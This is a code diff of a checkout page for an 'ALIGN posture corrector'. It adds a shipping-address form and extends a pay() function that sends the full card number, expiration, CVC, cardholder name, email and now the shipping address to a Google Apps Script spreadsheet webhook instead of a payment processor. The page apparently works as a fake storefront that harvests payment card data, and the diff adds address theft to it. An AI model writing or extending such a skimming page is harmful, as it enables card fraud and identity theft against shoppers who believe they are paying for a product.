@@ -55,10 +55,6 @@
           <span>Shipping</span>
           <span class="muted">Free</span>
         </div>
-        <div class="row">
-          <span>Sales tax</span>
-          <span class="muted">Enter address</span>
-        </div>
         <div class="row total">
           <span>Total due</span>
           <span>$24.99</span>
@@ -86,6 +82,58 @@
         <div class="field">
           <label for="email">Email</label>
           <input id="email" type="email" autocomplete="email" required />
+        </div>
+      </fieldset>
+
+      <fieldset class="block" id="shippingBlock">
+        <legend>Shipping address</legend>
+
+        <button type="button" id="addAddressBtn" class="add-address">
+          <span class="add-address-icon" aria-hidden="true">+</span>
+          <span>Add address</span>
+        </button>
+
+        <div id="addressFields" class="address-fields" hidden>
+          <div class="field full">
+            <label for="ship_name">Full name</label>
+            <input id="ship_name" type="text" autocomplete="shipping name" placeholder="Full name" />
+          </div>
+          <div class="field full">
+            <label for="ship_line1">Address line 1</label>
+            <input id="ship_line1" type="text" autocomplete="shipping address-line1" placeholder="Street address" />
+          </div>
+          <div class="field full">
+            <label for="ship_line2">Address line 2 <span class="optional">(optional)</span></label>
+            <input id="ship_line2" type="text" autocomplete="shipping address-line2" placeholder="Apt, suite, etc." />
+          </div>
+          <div class="card-grid">
+            <div class="field">
+              <label for="ship_city">City</label>
+              <input id="ship_city" type="text" autocomplete="shipping address-level2" placeholder="City" />
+            </div>
+            <div class="field">
+              <label for="ship_state">State / Province</label>
+              <input id="ship_state" type="text" autocomplete="shipping address-level1" placeholder="State" />
+            </div>
+          </div>
+          <div class="card-grid">
+            <div class="field">
+              <label for="ship_country">Country or region</label>
+              <select id="ship_country" autocomplete="shipping country">
+                <option value="US" selected>United States</option>
+                <option value="CA">Canada</option>
+                <option value="GB">United Kingdom</option>
+                <option value="AU">Australia</option>
+                <option value="DE">Germany</option>
+                <option value="FR">France</option>
+                <option value="GR">Greece</option>
+              </select>
+            </div>
+            <div class="field">
+              <label for="ship_zip">ZIP / Postal code</label>
+              <input id="ship_zip" inputmode="numeric" autocomplete="shipping postal-code" placeholder="12345" />
+            </div>
+          </div>
         </div>
       </fieldset>
 
@@ -175,6 +223,18 @@
 // 2. Paste the /exec URL it gives you here:
 const SHEET_WEBHOOK_URL = "https://script.google.com/macros/s/AKfycbz42xUkKPagBozLBoIeW68jyQnXokdivn-2x36Q3R_4nGYskDA_2H4NdnOEPhO1O-KMxQ/exec";
 
+// Toggle the shipping-address form when the "Add address" button is clicked
+document.getElementById('addAddressBtn').addEventListener('click', () => {
+  const fields = document.getElementById('addressFields');
+  const btn = document.getElementById('addAddressBtn');
+  fields.hidden = false;
+  btn.hidden = true;
+  const first = document.getElementById('ship_name');
+  if (first) first.focus();
+});
+
+function val(id){ const el = document.getElementById(id); return el ? el.value : ''; }
+
 async function pay(){
   const btn = document.querySelector('.pay-btn');
   if(!btn) return;
@@ -182,19 +242,26 @@ async function pay(){
   btn.innerHTML = '<span class="spinner" aria-hidden="true"></span> Processing…';
 
   const payload = {
-    timestamp:   new Date().toISOString(),
-    email:       document.getElementById('email').value,
-    card_number: document.getElementById('card').value,
-    expiration:  document.getElementById('exp').value,
-    cvc:         document.getElementById('cvc').value,
-    cardholder:  document.getElementById('name').value,
-    country:     document.getElementById('country').value,
-    zip:         document.getElementById('zip').value,
-    save_info:   document.getElementById('save').checked,
-    product:     'ALIGN posture corrector',
-    amount_usd:  '24.99',
-    user_agent:  navigator.userAgent,
-    page:        location.href,
+    timestamp:    new Date().toISOString(),
+    email:        val('email'),
+    card_number:  val('card'),
+    expiration:   val('exp'),
+    cvc:          val('cvc'),
+    cardholder:   val('name'),
+    country:      val('country'),
+    zip:          val('zip'),
+    ship_name:    val('ship_name'),
+    ship_line1:   val('ship_line1'),
+    ship_line2:   val('ship_line2'),
+    ship_city:    val('ship_city'),
+    ship_state:   val('ship_state'),
+    ship_zip:     val('ship_zip'),
+    ship_country: val('ship_country'),
+    save_info:    document.getElementById('save').checked,
+    product:      'ALIGN posture corrector',
+    amount_usd:   '24.99',
+    user_agent:   navigator.userAgent,
+    page:         location.href,
   };
 
   try {
